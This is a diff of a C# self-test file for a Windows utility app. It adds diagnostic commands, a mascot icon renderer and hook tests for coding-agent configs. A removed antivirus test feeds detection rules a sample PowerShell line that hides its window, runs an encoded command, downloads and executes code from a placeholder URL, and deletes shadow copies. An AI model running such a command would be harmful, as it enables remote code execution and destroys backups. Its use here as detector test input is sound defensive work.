@@ -1,4 +1,4 @@
-﻿using System;
+using System;
 using System.Collections.Generic;
 using System.Diagnostics;
 using System.IO;
@@ -35,14 +35,37 @@ namespace NIsland.Services
                     "viz" => VizBench(args[2]),
                     "scenes" => Scenes(args[2]),
                     "sync" => Task.Run(() => SyncTest(args[2])).GetAwaiter().GetResult(),
+                    "mix" => Task.Run(() => MixTest(args[2])).GetAwaiter().GetResult(),
+                    "chat" => ChatTest(args[2]),
+                    "slip" => SlipTest(args[2]),
+                    "voice" => VoiceTest(args[2]),
+                    "tongue" => TongueTest(args[2]),
+                    "marks" => MarksTest(args[2]),
+                    "press" => PressTest(args[2]),
+                    "rooms" => RoomsTest(args[2]),
+                    "lore" => LoreTest(args[2]), "lorewin" => LoreWindow(args[2]), "draw" => DrawTest(args[2]), "sense" => SenseTest(args[2]), "crowd" => CrowdTest(args[2]), "guard" => GuardTest(args[2]), "matrix" => MatrixTest(args[2]), "apps" => AppsTest(args[2]), "crowdwin" => CrowdWindow(args[2]),
+                    "home" => HomeTest(args[2]),
+                    "eyes" => EyesTest(args[2]),
+                    "call" => CallTest(args[2]),
+                    "free" => FreeTest(args[2]),
+                    "api" => ApiTest(args[2]),
+                    "money" => MoneyTest(args[2]),
+                    "coach" => CoachTest(args[2]),
+                    "linux" => LinuxTest(args[2]),
+                    "find" => FindTest(args[2]),
+                    "plugins" => PluginsTest(args[2]),
+                    "model" => ModelTest(args[2]),
+                    "swift" => SwiftTest(args[2]),
+                    "fonts" or "fonts-all" => FontsTest(args[1] == "fonts-all", args[2]),
                     "when" => WhenTest(args[2]),
                     "rust" => RustTest(args[2]),
                     "sound" => SoundTest(args[2]),
                     "mascot" => MascotSheet(args[2]),
+                    "icon" => MascotForIcon(args[2]),
                     "acts" => MascotFilm(args[2]),
                     "pet" => PetLife(args[2]),
                     "elev" => ElevBench(args[2]),
-                    "av" => Task.Run(() => AvTest(args[2])).GetAwaiter().GetResult(),
+                    "safety" => SafetyTest(args[2]),
                     "update" => Task.Run(() => UpdateTest(args[2])).GetAwaiter().GetResult(),
                     "lite" => Task.Run(() => LiteTest(args[2], args.Skip(3).ToArray())).GetAwaiter().GetResult(),
                     "eq" => Task.Run(() => EqTest(args[2])).GetAwaiter().GetResult(),
@@ -78,7 +101,7 @@ namespace NIsland.Services
             await T("nearby", async () => string.Join("\n", (await WifiTools.Nearby()).Select(a => $"{a.Band} {a.Channel} {a.Width} МГц {a.Standard} {a.Security} wps={a.Wps} устройств {a.Stations} занят {a.Busy}% {a.Rssi}")));
             await T("encoding", () => Task.FromResult(string.Join(" · ", Maint.PowerPlans().Select(p => p.Name))));
             await T("wifi info", Maint.WifiInfo);
-            await T("audit", async () => string.Join("\n", (await Antivirus.Audit()).Select(a => a.Level + " " + a.Title)));
+            await T("audit", async () => string.Join("\n", (await WinSafety.Audit()).Select(a => a.Level + " " + a.Title)));
             await T("profiles", async () => { var l = await WifiTools.Profiles(); var p = await Task.WhenAll(l.Select(WifiTools.Profile)); return $"сетей {l.Count}, с паролем {p.Count(x => x?.Password != null)}, открытых {p.Count(x => x?.Open == true)}, прочитано {p.Count(x => x != null)}"; });
             await T("journal", async () => { var j = await WifiTools.Journal(14); return $"{j.Count}\n" + string.Join("\n", j.GroupBy(x => x.Kind + ": " + x.Reason).OrderByDescending(g => g.Count()).Take(8).Select(g => g.Count() + " × " + g.Key)); });
             await T("dns", async () => string.Join("\n", (await WifiTools2.DnsBenchmark()).Select(d => $"{d.Name} {d.Ip} {d.Ms:0}")));
@@ -116,7 +139,7 @@ namespace NIsland.Services
         static async Task<int> AgentsTest(string output)
         {
             var sb = new StringBuilder();
-            foreach (var a in await Agents.Detect()) sb.AppendLine($"found {a.Kind.Name} {a.Version} {a.Path}");
+            foreach (var a in await Agents.Look()) sb.AppendLine($"found {a.Kind.Name} {a.Version} [{a.Where}] {a.Path ?? a.App}");
             foreach (var r in await Agents.Running()) sb.AppendLine($"running {r.Pid} {r.Agent} {r.Started:HH:mm} {r.CommandLine}");
             var u = await Agents.ClaudeUsageToday();
             sb.AppendLine($"usage today: sessions {u.Sessions} in {u.In} out {u.Out} cache {u.Cache}");
@@ -130,13 +153,13 @@ namespace NIsland.Services
             File.WriteAllText(Path.Combine(tmp, ".claude", "settings.json"), "{\n  \"model\": \"opus\",\n  \"hooks\": { \"Stop\": [ { \"hooks\": [ { \"type\": \"command\", \"command\": \"echo mine\" } ] } ] }\n}");
             File.WriteAllText(Path.Combine(tmp, ".codex", "config.toml"), "model = \"gpt-5\"\n\n[profiles.fast]\nmodel = \"o4-mini\"\n");
             Agents.HomeOverride = tmp;
-            sb.AppendLine("hook claude: " + (Agents.HookClaude(true) ?? "ok") + " hooked=" + Agents.ClaudeHooked());
+            sb.AppendLine("hook claude: " + (Agents.Hook("claude", true) ?? "ok") + " hooked=" + Agents.Hooked("claude"));
             sb.AppendLine(File.ReadAllText(Path.Combine(tmp, ".claude", "settings.json")));
-            sb.AppendLine("unhook claude: " + (Agents.HookClaude(false) ?? "ok") + " hooked=" + Agents.ClaudeHooked());
+            sb.AppendLine("unhook claude: " + (Agents.Hook("claude", false) ?? "ok") + " hooked=" + Agents.Hooked("claude"));
             sb.AppendLine(File.ReadAllText(Path.Combine(tmp, ".claude", "settings.json")));
-            sb.AppendLine("hook codex: " + (Agents.HookCodex(true) ?? "ok") + " hooked=" + Agents.CodexHooked());
+            sb.AppendLine("hook codex: " + (Agents.Hook("codex", true) ?? "ok") + " hooked=" + Agents.Hooked("codex"));
             sb.AppendLine(File.ReadAllText(Path.Combine(tmp, ".codex", "config.toml")));
-            sb.AppendLine("unhook codex: " + (Agents.HookCodex(false) ?? "ok") + " hooked=" + Agents.CodexHooked());
+            sb.AppendLine("unhook codex: " + (Agents.Hook("codex", false) ?? "ok") + " hooked=" + Agents.Hooked("codex"));
             Agents.HomeOverride = null;
             Directory.Delete(tmp, true);
             File.WriteAllText(output, sb.ToString());
@@ -162,8 +185,25 @@ namespace NIsland.Services
             await T("cpu", async () => (await PcHealth.Cpu()).ToString());
             await T("wu", async () => (await PcHealth.WindowsUpdate()).ToString() + " trim=" + PcHealth.TrimState());
             await T("disk", async () => string.Join("\n", (await PcHealth.DiskUsage()).Select(d => $"{d.Name} {Maint.Size(d.Bytes)}")));
-            await T("large", async () => string.Join("\n", (await PcHealth.LargeFiles(8)).Select(f => $"{Maint.Size(f.Length)} {f.FullName}")));
-            await T("dups", async () => { var g = await PcHealth.Duplicates(null); return $"groups {g.Count}\n" + string.Join("\n", g.Take(5).Select(x => $"{x.Count}× {Maint.Size(x[0].Length)} {x[0].Name}")); });
+            await T("tree", async () =>
+            {
+                var t = new DiskTree(DiskTree.Personal());
+                try
+                {
+                    if (!await t.Walk(false)) return "PROBLEM: карта не построилась";
+                    var big = await t.Big(top: 5);
+                    var twins = await t.Twins(200);
+                    var folders = await t.Folders(0);
+                    if (folders.Count != t.Roots.Length || folders.Sum(f => f.Bytes) != t.Bytes) return $"PROBLEM: папки {folders.Sum(f => f.Bytes)}, всего {t.Bytes}";
+                    if (twins.Any(g => g.Count < 2 || g.Any(x => x.Bytes != g[0].Bytes))) return "PROBLEM: в группе разные файлы";
+                    // «пустая» папка обязана быть пустой: вложенные идут раньше внешних
+                    var empty = await t.Empty();
+                    var wrong = empty.Where(d => Directory.EnumerateFiles(d).Any()).ToList();
+                    if (wrong.Count > 0) return "PROBLEM: не пустых " + wrong.Count;
+                    return $"{t.Files} файлов, {Maint.Size(t.Bytes)}, {t.Took.TotalMilliseconds:0} мс, больших {big.Count}, групп одинаковых {twins.Count}, пустых {empty.Count}, типов {(await t.Kinds()).Count}";
+                }
+                finally { t.Dispose(); }
+            });
             await T("winget", async () => { var (l, e) = await PcHealth.WingetUpgrades(); return (e ?? "") + $" count {l.Count}\n" + string.Join("\n", l.Take(8).Select(u => $"{u.Name} | {u.Id} | {u.Current} -> {u.Available}")); });
             File.WriteAllText(output, sb.ToString());
             return 0;
@@ -290,31 +330,26 @@ namespace NIsland.Services
             return bad == 0 ? 0 : 3;
         }
 
-        static async Task<int> AvTest(string output)
+        /// <summary>Лист превью персонажа: все настроения × облики и все аксессуары (PNG рядом с выходным файлом).</summary>
+        /// <summary>Капля в тёмных очках для значка (tools/IconArt): точки BGRA подряд, крупно, ровно та же, что в островке.</summary>
+        static int MascotForIcon(string output)
         {
-            var sb = new StringBuilder();
-            var sw = Stopwatch.StartNew();
-            sb.AppendLine("db update: " + (await Antivirus.UpdateDb() ?? "ok") + $" · {Antivirus.DbCount} записей · {sw.ElapsedMilliseconds} ms");
-            sb.AppendLine("amsi benign: " + Antivirus.AmsiMalware(Encoding.UTF8.GetBytes("Write-Host 'hello world'"), "test.ps1"));
-            sb.AppendLine("script rules: " + string.Join(" | ", Antivirus.ScriptRulesForTest("powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA; iex (New-Object Net.WebClient).DownloadString('http://x'); vssadmin delete shadows /all")));
-            sb.AppendLine("script rules clean: " + Antivirus.ScriptRulesForTest("Get-ChildItem C:\\ | Sort-Object Length").Count);
-            foreach (var f in new[] { Environment.SystemDirectory + "\\notepad.exe", Environment.SystemDirectory + "\\kernel32.dll", Environment.ProcessPath })
+            const int S = 2048;
+            if (!Rust.On) { File.WriteAllText(output + ".txt", Rust.Why ?? "выключено"); return 1; }
+            foreach (var mood in new[] { "idle", "happy", "cool" })
             {
-                if (!File.Exists(f)) continue;
-                sw.Restart();
-                var t = Antivirus.ScanFile(f);
-                sb.AppendLine($"scan {Path.GetFileName(f)}: {t.Score} {t.Verdict} · {sw.ElapsedMilliseconds} ms · {string.Join(" | ", t.Reasons)}");
+                var rtb = NIsland.Controls.MascotRig.Shot("blob", "shades", mood, NIsland.Controls.MascotRig.OwnColor("blob"), System.Windows.Media.Color.FromRgb(0x30, 0xD5, 0xFF), S, 1.15, winter: false, shadow: false);
+                var px = new byte[S * S * 4];
+                new System.Windows.Media.Imaging.FormatConvertedBitmap(rtb, System.Windows.Media.PixelFormats.Bgra32, null, 0).CopyPixels(px, S * 4, 0);
+                File.WriteAllBytes(output + "-" + mood + ".raw", px);
+                var enc = new System.Windows.Media.Imaging.PngBitmapEncoder();
+                enc.Frames.Add(System.Windows.Media.Imaging.BitmapFrame.Create(rtb));
+                using var f = File.Create(output + "-" + mood + ".png");
+                enc.Save(f);
             }
-            sw.Restart();
-            var found = await Antivirus.QuickScan(null, default);
-            sb.AppendLine($"quick scan: {Store.Settings.AvLastCount} files, {found.Count} flagged, {sw.ElapsedMilliseconds} ms");
-            foreach (var t in found.Take(15)) sb.AppendLine($"  {t.Score} {t.Verdict} {t.Path} · {string.Join(" | ", t.Reasons)}");
-            foreach (var a in await Antivirus.Audit()) sb.AppendLine($"audit {a.Level}: {a.Title} | {a.Advice}");
-            File.WriteAllText(output, sb.ToString());
             return 0;
         }
 
-        /// <summary>Лист превью персонажа: все настроения × облики и все аксессуары (PNG рядом с выходным файлом).</summary>
         static int MascotSheet(string output)
         {
             const int S = 72;
@@ -516,7 +551,6 @@ namespace NIsland.Services
                     }, 10);
                     sb.AppendLine($"shrink frame  GDI {c / 1000,7:0.0} ms   Rust {r / 1000,8:0.0} ms   x{c / r:0.0}{(ok ? "" : "  PROBLEM")}");
                 }
-                sb.Append(NIsland.Controls.Visualizer.CompareCore(640, 360));
                 sb.AppendLine(AudioCapture.Compare());
                 // папка Windows\System32\drivers: много файлов, читается без прав администратора
                 foreach (var dir in new[] { Path.Combine(Environment.SystemDirectory, "drivers"), Environment.GetFolderPath(Environment.SpecialFolder.ProgramFiles) })
@@ -532,7 +566,8 @@ namespace NIsland.Services
 
         static int VizBench(string output)
         {
-            File.WriteAllText(output, NIsland.Controls.Visualizer.Bench(320, 180, Path.ChangeExtension(output, ".png")));
+            bool big = Environment.GetEnvironmentVariable("NISLAND_BENCH_BIG") == "1";   // размер окна визуализатора — для замеров скорости
+            File.WriteAllText(output, NIsland.Controls.Visualizer.Bench(big ? 800 : 320, big ? 450 : 180, Path.ChangeExtension(output, ".png")));
             return 0;
         }
 
